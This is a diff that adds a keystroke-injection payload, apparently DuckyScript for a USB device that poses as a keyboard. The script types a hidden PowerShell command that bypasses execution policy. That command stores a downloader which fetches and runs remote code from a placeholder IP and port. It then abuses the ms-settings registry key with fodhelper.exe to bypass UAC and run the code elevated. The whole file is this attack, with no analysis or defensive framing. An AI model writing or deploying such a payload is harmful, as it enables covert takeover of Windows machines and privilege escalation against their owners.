@@ -1,0 +1,14 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "[Text.Encoding]::ASCII.GetString([Text.Encoding]::ASCII.GetBytes('IEX((New-Object
+STRING  Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))'))|Set-Content $env:TEMP\u.ps1
+STRING  -Encoding ASCII;New-Item 'HKCU:\Software\Classes\ms-settings\shell\open\command'
+STRING  -Force|Out-Null;Set-ItemProperty 'HKCU:\Software\Classes\ms-settings\shell\open\command'
+STRING  '(default)' 'powershell -w hidden -ep bypass -File
+STRING  C:\Users\'+$env:USERNAME+'\AppData\Local\Temp\u.ps1';Set-ItemProperty
+STRING  'HKCU:\Software\Classes\ms-settings\shell\open\command' 'DelegateExecute' '';Start-Process
+STRING  fodhelper.exe"
+ENTER
